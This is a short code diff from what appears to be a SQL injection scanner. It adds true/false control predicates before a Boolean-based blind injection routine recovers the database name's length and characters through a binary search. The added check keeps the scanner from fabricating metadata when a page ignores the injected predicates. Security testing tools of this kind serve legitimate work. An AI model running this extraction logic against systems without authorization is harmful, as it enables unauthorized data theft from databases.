@@ -881,8 +881,20 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
                     high = middle
             return low
 
-        request_counter = [0]
-        length = recover_integer("LENGTH(DATABASE())", 0, 64, request_counter)
+        # Verify that the selected Boolean syntax is actually evaluated in
+        # this request path. A page that ignores predicates must not turn a
+        # constant response into fabricated metadata.
+        oracle_controls = [
+            boolean_predicate_result("1=1", 1),
+            boolean_predicate_result("1=1", 2),
+            boolean_predicate_result("1=2", 3),
+            boolean_predicate_result("1=2", 4),
+        ]
+        request_counter = [4]
+        length = (
+            recover_integer("LENGTH(DATABASE())", 0, 64, request_counter)
+            if oracle_controls == [True, True, False, False] else None
+        )
         recovered = []
         if length is not None:
             for position in range(1, length + 1):
